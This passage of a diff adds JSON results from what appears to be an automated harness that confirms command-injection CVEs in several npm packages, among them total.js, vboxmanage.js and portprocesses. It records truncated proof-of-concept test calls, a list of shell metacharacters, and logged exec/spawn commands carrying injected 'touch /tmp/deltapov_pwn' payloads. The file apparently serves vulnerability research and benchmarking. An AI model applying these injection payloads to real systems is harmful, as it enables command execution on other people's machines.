+      "patchaware_confirm_det": true,
+      "patchaware_metachar": "|",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger | is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2017-16034",
+      "pkg": "pidusage",
+      "ver": "1.0.0",
+      "mode": "B",
+      "poc_call": "test(\"Command Injection in pidusage\", (done) => { expect.assertions(1); const os = require(\"os\"); os.platform = () => { return \"freebsd\"; }; const roar_pidusage = require(\"pidusage\"); const fs = requi",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "N",
+      "det_hits": [],
+      "det_reached": false,
+      "poc_payload_reached": false,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": false,
+      "det_sink_cmds": [],
+      "det_threw": "/app/node_modules/pidusage/lib/stats.js:113\n      stdout = stdout.replace(/^\\s+/, '').replace(/\\s\\s+/g, ' ').split(' ')\n                      ^\n\nTypeError: Cann",
+      "det_error": "harness_no_output",
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": false,
+      "blind_metachar": null,
+      "patchaware_confirm_det": false,
+      "patchaware_metachar": null,
+      "blind_confirm": {
+        "p": 0.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true
+      },
+      "patchaware_confirm": {
+        "p": 0.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true
+      },
+      "delta_trigger_outside_menu": "N"
+    },
+    {
+      "cve": "CVE-2020-28494",
+      "pkg": "total.js",
+      "ver": "3.4.6",
+      "mode": "B",
+      "poc_call": "test(\"Command Injection in total.js\", (done) => { expect.assertions(2); const total = require(\"total.js\"); const fs = require(\"fs\"); const path = \"./total_js\"; try { if (fs.existsSync(path)) { fs.unli",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        "`",
+        "$("
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "spawn :: gm convert - +profile '*' x;touch /tmp/deltapov_pwn:-",
+        "spawn :: gm convert - +profile '*' x|touch /tmp/deltapov_pwn:-",
+        "spawn :: gm convert - +profile '*' x&touch /tmp/deltapov_pwn:-",
+        "spawn :: gm convert - +profile '*' x`touch /tmp/deltapov_pwn`:-",
+        "spawn :: gm convert - +profile '*' x$(touch /tmp/deltapov_pwn):-",
+        "spawn :: gm convert - +profile '*' x\ntouch /tmp/deltapov_pwn:-"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": "backtick",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": "backtick",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger backtick is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2021-23363",
+      "pkg": "kill-by-port",
+      "ver": "0.0.1",
+      "mode": "B",
+      "poc_call": "test(\"Command Injection in kill-by-port\", () => { expect.assertions(2); const kill_by_port = require(\"kill-by-port\"); const fs = require(\"fs\"); const path = \"./kill-by-port\"; try { if (fs.existsSync(p",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        ";"
+      ],
+      "det_reached": true,
+      "poc_payload_reached": false,
+      "generic_confirmed": true,
+      "generic_confirm_metachar": ";",
+      "det_any_sink": false,
+      "det_sink_cmds": [],
+      "det_threw": "no_locoracle_line",
+      "det_error": "harness_no_output",
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": ";",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": ";",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger ; is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2019-10783",
+      "pkg": "vboxmanage.js",
+      "ver": "1.0.6",
+      "mode": "B",
+      "poc_call": "test(\"Command Injection in vboxmanage.js\", () => { expect.assertions(2); const VBox = require(\"vboxmanage.js\"); const fs = require(\"fs\"); const path = \"./vboxmanag-js\"; try { if (fs.existsSync(path)) ",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        "`",
+        "$("
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: vboxmanage -nologo startvm x;touch /tmp/deltapov_pwn --type headless",
+        "execFile :: vboxmanage -nologo startvm x;touch /tmp/deltapov_pwn --type headless",
+        "exec :: vboxmanage -nologo startvm x|touch /tmp/deltapov_pwn --type headless",
+        "execFile :: vboxmanage -nologo startvm x|touch /tmp/deltapov_pwn --type headless",
+        "exec :: vboxmanage -nologo startvm x&touch /tmp/deltapov_pwn --type headless",
+        "execFile :: vboxmanage -nologo startvm x&touch /tmp/deltapov_pwn --type headless"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": "backtick",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": "backtick",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger backtick is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2021-23348",
+      "pkg": "portprocesses",
+      "ver": "1.0.4",
+      "mode": "B",
+      "poc_call": "test(\"Command Injection in portprocesses\", () => { expect.assertions(2); const portprocesses = require(\"portprocesses\"); const fs = require(\"fs\"); const path = \"./portprocesses\"; try { if (fs.existsSy",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        ";",
+        "|",
+        "&",
+        "`",
+        "$(",
+        "\n"
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: kill x;touch /tmp/deltapov_pwn",
+        "execFile :: kill x;touch /tmp/deltapov_pwn",
+        "exec :: kill x|touch /tmp/deltapov_pwn",
+        "execFile :: kill x|touch /tmp/deltapov_pwn",
+        "exec :: kill x&touch /tmp/deltapov_pwn",
+        "execFile :: kill x&touch /tmp/deltapov_pwn"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": ";",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": ";",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger ; is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    }
+  ]
+}
